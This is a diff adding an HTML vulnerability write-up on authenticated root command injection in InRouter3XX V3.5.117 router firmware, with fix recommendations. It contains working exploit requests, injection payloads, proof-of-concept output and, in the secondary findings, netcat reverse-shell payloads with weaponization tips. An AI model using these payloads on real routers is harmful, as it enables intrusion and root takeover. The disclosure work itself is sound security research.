@@ -1,0 +1,437 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="author" content="Sarthak Misraa">
+<title>InRouter3XX V3.5.117 -- Authenticated Root RCE (fully remote) | Duckie</title>
+<link rel="stylesheet" href="../../style.css">
+<link rel="stylesheet" href="../vulns.css">
+<link rel="stylesheet" href="../../styles/dracula.css">
+<script defer src="../../js/highlight.pack.js"></script>
+</head>
+<body>
+<nav aria-label="Breadcrumb"><a href="../../index.html">Home</a> | <a href="../index.html">Vulnerabilities</a> | <a href="index.html">InHand Networks</a></nav>
+<main><h1 id="inrouter3xx-v35117-authenticated-root-rce-fully-remote">InRouter3XX V3.5.117 -- Authenticated Root RCE (fully remote)</h1>
+<p><strong>Firmware:</strong> <code>InRouter3XX-V3.5.117.bin</code> -- SHA256 <code>c2b77c44036dcdec2be637015655bd0e28d1eda4996ea994e8a5bff9167c24a1</code>
+<strong>Class:</strong> CWE-78 (command injection) + CWE-20 (missing input validation)
+<strong>Access needed:</strong> any <strong>write-enabled</strong> web account -- the primary admin or a
+secondary read/write account (lab default <code>adm</code> / <code>123456</code>)
+<strong>Impact:</strong> arbitrary commands as <strong>root</strong>, in two HTTP requests
+<strong>Status:</strong> demonstrated end-to-end in the QEMU lab (2026-10-16); success verified
+over HTTP alone -- no serial console, no file-write primitive, no local access</p>
+<hr/>
+<h2 id="1-the-bugs-in-one-minute">1. The bugs in one minute</h2>
+<p>The router keeps settings in a memory table (nvram). Two flaws combine:</p>
+<p><strong>Bug 1 -- unvalidated settings import.</strong>
+<code>upload.cgi</code> with <code>type=inex</code> imports a <code>key=value</code> file into nvram with <strong>no
+checks at all</strong> (<code>filevars2nvram()</code>, libnvram <code>0x1c478</code>). Every other path to
+nvram validates against a 701-entry whitelist of known keys. This one doesn't,
+so any internal key can be set to any value.</p>
+<p><strong>Bug 2 -- a setting that is executed by a shell.</strong>
+The WiFi status page runs:</p>
+<pre><code class="language-c">// stainfo @ 0x4170fc (reconstructed)
+snprintf(cmd, sizeof(cmd), "iwpriv %s show stainfo",
+         nvram_safe_get("wl0_iface"));       // not sanitized
+popen(cmd, "r");                             // sink @ 0x4171f8
+</code></pre>
+<p>Its sibling <code>wlscan()</code> validates the same key with <code>is_valid_option_str()</code>;
+<code>stainfo()</code> forgot. So whatever <code>wl0_iface</code> holds gets pasted into a root
+shell command. Set it to <code>;command;</code> and the shell runs:</p>
+<pre><code>iwpriv ;command; show stainfo
+</code></pre>
+<p><strong>The delivery trick that connects them.</strong>
+Bug 1 needs a file on the router. Uploaded files are saved to <code>/tmp/&lt;name&gt;</code>,
+but the importer opens the <code>filename</code> form field -- and that <em>text</em> field
+rejects <code>/</code>, so you can't just type <code>/tmp/...</code>. The gap closer: when the
+multipart parser saves an uploaded file, it <strong>writes the <code>/tmp/&lt;name&gt;</code> path
+back into the form field of the same name, in code, where the <code>/</code> filter
+never applies</strong>. So an upload field <em>named</em> <code>filename</code> hands the importer the
+absolute <code>/tmp</code> path of attacker-controlled content.</p>
+<p><strong>How low can the attacker's privileges be?</strong> Tested account-by-account
+(2026-10-16): the only gate that holds is <em>write permission</em>. A secondary
+<strong>read-only</strong> account is refused at <code>upload.cgi</code>; a secondary
+<strong>read/write</strong> account gets full root RCE -- the primary admin is never
+needed. Changing router settings is supposed to be the ceiling for such an
+account, not root command execution.</p>
+<hr/>
+<h2 id="2-the-exploit-two-requests">2. The exploit -- two requests</h2>
+<p><strong>Request 1 -- plant the payload</strong> (authenticated POST):</p>
+<pre><code>POST /upload.cgi   (multipart/form-data)
+
+name="type"        -&gt; inex
+name="filename"    -&gt; an UPLOAD FIELD (not a text field)
+   filename="a1b2c3.vars"
+   content:  wl0_iface=;cat /proc/self/status &gt; pwn.txt 2&gt;&amp;1;
+</code></pre>
+<p>What the parser (input callback <code>0x412a30</code>) does with the file part:</p>
+<div aria-label="Scrollable table" class="table-scroll" role="region" tabindex="0"><table>
+<thead>
+<tr>
+<th>Address</th>
+<th>Action</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>0x412dc0</code></td>
+<td>sees <code>filename="</code> -&gt; this is a file part</td>
+</tr>
+<tr>
+<td><code>0x412e60</code></td>
+<td>saves it to <strong><code>/tmp/&lt;name&gt;</code></strong> (<code>"/tmp/%s"</code>, mode <code>wb</code>)</td>
+</tr>
+<tr>
+<td>--</td>
+<td>refuses to overwrite an existing file (random name dodges this)</td>
+</tr>
+<tr>
+<td>end of part</td>
+<td>sets the form field <code>filename</code> = <strong><code>/tmp/&lt;name&gt;</code></strong> (programmatic -- no <code>/</code> filter)</td>
+</tr>
+</tbody>
+</table></div>
+<p>What the handler (output callback <code>0x410bfc</code>) does next:</p>
+<div aria-label="Scrollable table" class="table-scroll" role="region" tabindex="0"><table>
+<thead>
+<tr>
+<th>Address</th>
+<th>Action</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>0x410d54</code></td>
+<td><code>type == "inex"</code></td>
+</tr>
+<tr>
+<td><code>0x410fe0</code></td>
+<td><code>filevars2nvram("/tmp/&lt;name&gt;")</code> -&gt; <strong>nvram_set("wl0_iface", ";command;")</strong></td>
+</tr>
+<tr>
+<td><code>0x410ff0</code></td>
+<td><code>unlink()</code> -- removes the temp file automatically</td>
+</tr>
+</tbody>
+</table></div>
+<p><strong>Request 2 -- run it</strong> (authenticated GET):</p>
+<pre><code>GET /status-wlanclients.jsp
+</code></pre>
+<p>The page's <code>&lt;% stainfo(); %&gt;</code> tag executes the command as root. The example
+payload drops <code>/proc/self/status</code> into the webroot (<code>/www</code>, httpd's cwd),
+which is then fetched back over plain HTTP as proof.</p>
+<p>Planting can be confirmed over HTTP too -- the <code>getinfo.cgi</code> read oracle:</p>
+<pre><code>POST /getinfo.cgi (Basic auth)   body: wl0_iface
+wl0_iface=;cat /proc/self/status &gt; pwn.txt 2&gt;&amp;1;
+</code></pre>
+<hr/>
+<h2 id="3-proof-of-concept">3. Proof of Concept</h2>
+<p><strong><code>poc-rce-remote.py</code></strong> -- verified run (2026-10-16):</p>
+<pre><code>$ python3 poc-rce-remote.py http://127.0.0.1:18080 adm 123456
+[*] target http://127.0.0.1:18080 (user adm)
+[+] logged in
+[+] payload executed (stainfo popen)
+[+] GET /pwn.txt -&gt; 'Uid:\t0\t0\t0\t0'
+[+] ROOT RCE CONFIRMED -- fully remote (2 authenticated HTTP requests)
+[*] cleaned up; wl0_iface = 'wl0_iface=ra0'
+</code></pre>
+<p>The script logs in, plants, triggers, verifies <code>Uid: 0</code> over HTTP, then
+cleans up (removes the proof file, restores <code>wl0_iface</code>). It never touches
+the serial console. Also verified with a secondary read/write account
+(<code>low_priv</code>) instead of <code>adm</code> -- identical result.</p>
+<hr/>
+<h2 id="4-why-the-routers-defenses-dont-stop-it">4. Why the router's defenses don't stop it</h2>
+<p>Every route to nvram is validated -- except the one we use:</p>
+<div aria-label="Scrollable table" class="table-scroll" role="region" tabindex="0"><table>
+<thead>
+<tr>
+<th>Path to nvram</th>
+<th>Validated?</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Web forms (<code>apply.cgi</code>)</td>
+<td>yes -- 701-key whitelist</td>
+</tr>
+<tr>
+<td>Config file load</td>
+<td>yes -- whitelist</td>
+</tr>
+<tr>
+<td>Config import (<code>type=config</code>)</td>
+<td>yes -- whitelist</td>
+</tr>
+<tr>
+<td><strong><code>inex</code> import (<code>filevars2nvram</code>)</strong></td>
+<td><strong>no -- any key, any value</strong></td>
+</tr>
+</tbody>
+</table></div>
+<p>And both filters that look relevant to delivery don't apply:</p>
+<ul>
+<li>the no-<code>/</code> rule guards only the <code>filename</code> <strong>text</strong> field -- the parser's
+  programmatic set bypasses it;</li>
+<li>the <code>filename</code> field can also open any pre-existing <code>key=value</code> file
+  cwd-relative (secondary arbitrary-read issue).</li>
+</ul>
+<hr/>
+<h2 id="5-scope-limits-reliability">5. Scope, limits, reliability</h2>
+<ul>
+<li><strong>Auth required:</strong> a web account with <strong>write access</strong> -- the primary admin
+  (<code>adm_user</code>) or any secondary account with read/write permission
+  (<code>adm_users</code> role <code>0</code>). Verified empirically (A/B, 2026-10-16): a
+  secondary <strong>read-only</strong> account (role <code>1</code>) is blocked at <code>upload.cgi</code>
+  ("does not have permission to upload files", <code>have_write_access</code> @
+  <code>0x412030</code> works as designed), while a secondary read/write account gets
+  full root RCE. No unauthenticated path is claimed.</li>
+<li><strong>Writable <code>/www</code> is only needed for the proof-fetch trick</strong>, not for the
+  RCE itself. On read-only webroots the command still runs; verify via any
+  side effect it produces.</li>
+<li><strong>Reliability quirks:</strong> use a unique upload filename (no-overwrite check on
+  <code>/tmp</code>), and put the <code>type</code> part before the file part (the parser checks
+  the type while saving).</li>
+<li><strong>Lab fidelity:</strong> QEMU lab, no WiFi hardware, adapted startup -- documented
+  in <code>emulation/README.txt</code>. The vulnerable code paths are fully generic.
+  Physical-router claims (WAN exposure, provisioning) were not tested.</li>
+</ul>
+<p>Research lessons worth keeping:</p>
+<ul>
+<li>A marker check that substring-matched the serial console's <em>echoed command</em>
+  once produced a false "RCE CONFIRMED" -- always match exact output lines.</li>
+<li>The original "needs serial console" conclusion was self-inflicted: an early
+  attempt left a stale <code>/tmp/poc.vars</code>, and the no-overwrite check silently
+  killed every later upload. The technique was right; the test order was wrong.</li>
+</ul>
+<hr/>
+<h2 id="6-secondary-findings">6. Secondary findings</h2>
+<ol>
+<li><strong>Injection-ready values in whitelisted keys -- SECOND RCE PATH,
+   statically confirmed end-to-end (2026-10-16).</strong>
+<code>apply.cgi</code> accepts <code>;</code>, <code>&amp;</code>, <code>$()</code>, <code>\n</code>, <code>\</code> in 221 keys
+   (<code>validate_text*</code> reject-lists are tiny). Proven stored:
+   <code>ntp_server=10.1.2.3;touch /tmp/P2</code>. Two consumers in <code>systools</code>
+   (traced at instruction level):</li>
+</ol>
+<p><strong>pppd (<code>start_ppp</code>):</strong>
+<code>wanX_ppp_options</code> (<code>validate_text</code>, 256 chars -- rejects only
+   <code>' " | \</code> &lt; &gt;<code>) is written **verbatim** into the pppd peer file and
+   executed:
+   ```
+   systools 0x423aac: sprintf(key,"wan%d_ppp_options",n) -&gt; nvram_safe_get
+   systools 0x424214: fprintf(peers, "%s\n", value)      &lt;- verbatim
+   systools 0x4235bc: sprintf(path,"/etc/ppp/peers/wan%d",n) -&gt; fopen "w"
+   systools 0x423e90: execvp("pppd", {"pppd","call","wan%d"})
+   ```</code>pppd call wanN<code>parses that file --</code>pty <command/><code>runs the command
+   through a shell **as root** when the link comes up (modem/PPPoE -- the
+   product's core feature). No rejected characters are needed:</code>pty /bin/sh -c nc 10.1.2.3 4444 -e /bin/sh` passes validation.</p>
+<p><strong>OpenVPN (<code>do_openvpn_tunnels</code>):</strong>
+<code>openvpn_ovpn1-4</code> (<code>validate_text1</code>, <strong>32 KB, quotes and newlines
+   allowed</strong>) -&gt; <code>nvram2file</code> (libnvram: <code>fopen("w") -&gt; fputs(value)</code> --
+   verbatim) into <code>&lt;tunnel&gt;.conf</code> under <code>/etc/openvpn</code>, then:
+   <code>systools 0x477160ff: execvp("openvpn", {"openvpn","--cd","/etc/openvpn",
+                              "--config",&lt;conf&gt;,"--askpass",...})</code>
+   The vendor itself appends <code>up/route-up/down</code> script directives to the
+   same file -- an attacker's config lines execute the same way <strong>as root</strong>
+   when the tunnel starts (e.g. <code>script-security 2</code> + <code>up &lt;script&gt;</code>, with
+   a second ovpn key holding the script itself).</p>
+<p>Same privilege floor as the main chain (authenticated write-enabled
+   account) but a completely independent sink in a different binary.</p>
+<p><strong>Live validation in the lab (2026-10-16, incl. the PPPoE lab):</strong>
+   - <code>apply.cgi</code> accepted and stored the payload verbatim through the real
+     web path, including backslash escapes -- <strong>executed as a secondary
+     read/write (<code>low_priv</code>) account</strong>, not just <code>adm</code>.
+   - In the PPPoE lab (second guest running the original <code>pppoe-server</code>,
+     router's original <code>pppd</code> + <code>rp-pppoe.so</code>, live session with full
+     PADI/PADO/PADR/PADS/IPCP negotiation), the stored string placed in
+     <code>/etc/ppp/peers/wan1</code> (exactly what systools' <code>fprintf</code> produces) and
+     pppd invoked exactly as systools does (<code>pppd call wan1</code>) resulted in
+     <strong>pppd executing the <code>pty</code> payload as root</strong> -- root-owned markers
+     (<code>/tmp/P2</code>, <code>/tmp/P4</code>, <code>/tmp/PPP_LOWPRIV</code>). Note: this embedded pppd
+     build rejects the <code>connect</code> option; <code>pty</code> is the working payload form.
+   - Quote-free weaponization (all chars pass <code>validate_text</code>):
+     1. single command with args -- escape every space:
+        <code>pty /bin/touch\ /tmp/PWN</code> \u2705 executed
+     2. arbitrary multi-line script -- one key holds <code>pty /bin/sh\ /etc/ppp/peers/wan2</code>,
+        the second key (<code>wan2_ppp_options</code>, newlines allowed) holds the script
+        itself; <code>sh</code> runs it without needing the exec bit \u2705 executed
+     3. reverse shell: <code>pty /bin/nc\ &lt;ip&gt;\ &lt;port&gt;\ -e\ /bin/sh</code>
+   - The only link not dynamically stepped through is the <code>service wan start</code>
+     -&gt; <code>start_wan(1)</code> orchestration call: statically traced, but the lab's
+     missing modem hardware blocks the dial-up monitor loop. Every other
+     link is proven live.
+2. <strong><code>$AES$</code> fail-open.</strong> For 20 flagged keys, a value starting <code>$AES$</code> that
+   fails to decrypt validates as empty and is stored anyway.
+3. <strong>Factory WiFi blob crypto reproducible.</strong> <code>WIFI-DEC.BIN</code> = OpenSSL <code>enc</code>
+   with <code>EVP_BytesToKey(aes-256-cbc, sha256, salt, passphrase=serialnum)</code>;
+   any admin can craft blobs that the wifi upload path <code>dd</code>s to <code>/dev/mtd7</code>.
+4. <strong>Arbitrary file read into nvram</strong> via the <code>inex</code> <code>filename</code> field
+   (cwd-relative, any <code>key=value</code> file on the filesystem).
+5. <strong>Info leak:</strong> <code>getinfo.cgi</code> (Basic auth) returns any nvram key's value.</p>
+<hr/>
+<h2 id="7-exec-sink-audit-reference">7. Exec-sink audit (reference)</h2>
+<p>36 functions in httpd contain <code>system</code>/<code>popen</code>/<code>execl</code>. Post-engagement status:</p>
+<div aria-label="Scrollable table" class="table-scroll" role="region" tabindex="0"><table>
+<thead>
+<tr>
+<th>Handler / function</th>
+<th>Sink</th>
+<th>Input source</th>
+<th>Verdict</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong><code>stainfo</code> @0x4170fc</strong></td>
+<td><code>popen</code> 0x4171f8</td>
+<td><strong><code>wl0_iface</code>, unvalidated</strong></td>
+<td><strong>EXPLOITABLE (this report)</strong></td>
+</tr>
+<tr>
+<td><code>wlscan</code> @0x416760</td>
+<td><code>system</code>/<code>popen</code> x5</td>
+<td><code>wl0_iface</code> via <code>is_valid_option_str</code></td>
+<td>safe</td>
+</tr>
+<tr>
+<td>ping.cgi @0x41857c</td>
+<td><code>web_pipecmd</code></td>
+<td><code>addr</code> charset-checked, <code>option</code> whitelisted</td>
+<td>safe</td>
+</tr>
+<tr>
+<td>ping timer @0x40f5ec</td>
+<td><code>system</code>x2, <code>execl</code></td>
+<td><code>dst</code> charset + resolver validated</td>
+<td>safe</td>
+</tr>
+<tr>
+<td>trace.cgi @0x418364</td>
+<td><code>web_pipecmd</code></td>
+<td>same validators as ping</td>
+<td>safe</td>
+</tr>
+<tr>
+<td>arping action_result @0x408574</td>
+<td><code>system</code> (<code>sed</code>)</td>
+<td><code>dst</code> validated (<code>validate_iprange</code>+<code>inet_pton</code>)</td>
+<td>safe</td>
+</tr>
+<tr>
+<td>tcpdump.cgi @0x4187f0</td>
+<td>fork+<code>system</code></td>
+<td>iface system-derived; filter whitelisted</td>
+<td>safe</td>
+</tr>
+<tr>
+<td>iodigital.cgi @0x40962c</td>
+<td><code>web_pipecmd</code> x2</td>
+<td>params <code>strcmp</code>-gated</td>
+<td>safe</td>
+</tr>
+<tr>
+<td>wifi.cgi @0x410328 / upload @0x410980</td>
+<td><code>system</code> (<code>mtd-*</code>, <code>dd</code>)</td>
+<td>factory serial / decrypted blob</td>
+<td>crypto broken (\xa76.3)</td>
+</tr>
+<tr>
+<td>wireguard.cgi @0x40c030</td>
+<td><code>popen</code> x6</td>
+<td>constant commands</td>
+<td>safe</td>
+</tr>
+<tr>
+<td>viewlog / viewdnslog / viewconntrack</td>
+<td><code>web_pipecmd</code>, <code>system</code></td>
+<td>constants + <code>%d</code></td>
+<td>safe</td>
+</tr>
+<tr>
+<td>traffic_analysis @0x418ebc</td>
+<td><code>system</code>x3</td>
+<td>constant commands</td>
+<td>safe</td>
+</tr>
+<tr>
+<td>qrate (API) @0x41a8b0</td>
+<td><code>popen</code> (<code>tc ... %s</code>)</td>
+<td><code>wan_iface</code> (system-derived)</td>
+<td>safe</td>
+</tr>
+<tr>
+<td>devlist @0x41c1ac</td>
+<td><code>popen</code></td>
+<td>constant <code>iwpriv ra0 show stainfo</code></td>
+<td>safe</td>
+</tr>
+<tr>
+<td>reboot / unlock / cert-mgr / settime</td>
+<td><code>system</code> / <code>execvp</code></td>
+<td>constants / argv (no shell)</td>
+<td>safe</td>
+</tr>
+<tr>
+<td>captive portal auth @0x41dca0</td>
+<td><code>system</code>/<code>popen</code></td>
+<td>portal off by default; peer IP from <code>inet_ntoa</code></td>
+<td>not reachable in default config</td>
+</tr>
+</tbody>
+</table></div>
+<hr/>
+<h2 id="8-fix-recommendations">8. Fix recommendations</h2>
+<ol>
+<li><code>stainfo()</code> (and every command builder): never interpolate config values
+   into shell strings -- use <code>execvp</code> argv form; apply <code>is_valid_option_str</code>
+   to <code>wl0_iface</code> like <code>wlscan()</code> already does.</li>
+<li>Route <code>filevars2nvram()</code> through the descriptor-table validation (or lock
+   the <code>inex</code> import to a fixed schema); check its return value.</li>
+<li>Replace reject-list validation (<code>validate_text*</code>) with per-key allowlists.</li>
+<li>Treat the multipart parser's <code>/</code>-filter and no-overwrite behavior as
+   defense-in-depth only -- not the security boundary.</li>
+</ol>
+<hr/>
+<h2 id="9-artifacts">9. Artifacts</h2>
+<div aria-label="Scrollable table" class="table-scroll" role="region" tabindex="0"><table>
+<thead>
+<tr>
+<th>File</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>poc-rce-remote.py</code></td>
+<td><strong>Primary PoC</strong> -- fully remote, 2 requests, HTTP-only verification</td>
+</tr>
+<tr>
+<td><code>poc-rce.py</code></td>
+<td>Superseded lab variant (serial-console planting) -- historical</td>
+</tr>
+<tr>
+<td><code>emulation/exploit-inex.py</code></td>
+<td>Early exploit-development script (failed on a stale <code>/tmp</code> file; see \xa75)</td>
+</tr>
+<tr>
+<td><code>emulation/probe-inject.py</code></td>
+<td>Phase-1 blanket injection probe (33 CGIs x 6 payloads)</td>
+</tr>
+<tr>
+<td><code>analysis/httpd/got_taint.py</code></td>
+<td>GOT-aware taint engine (produced the \xa77 sink catalog)</td>
+</tr>
+<tr>
+<td><code>analysis/httpd/window.py</code>, <code>libwindow.py</code></td>
+<td>Annotated disassembly tooling</td>
+</tr>
+<tr>
+<td><code>/tmp/opencode/nvram-key-validators.json</code></td>
+<td>Full 701-key whitelist map</td>
+</tr>
+</tbody>
+</table></div></main>
+<footer><a href="../../index.html">Home</a> | <a href="../index.html">Vulnerabilities</a> | <a href="index.html">InHand Networks</a></footer>
+<script>window.addEventListener('DOMContentLoaded', function () { if (window.hljs) hljs.highlightAll(); });</script>
+</body>
+</html>
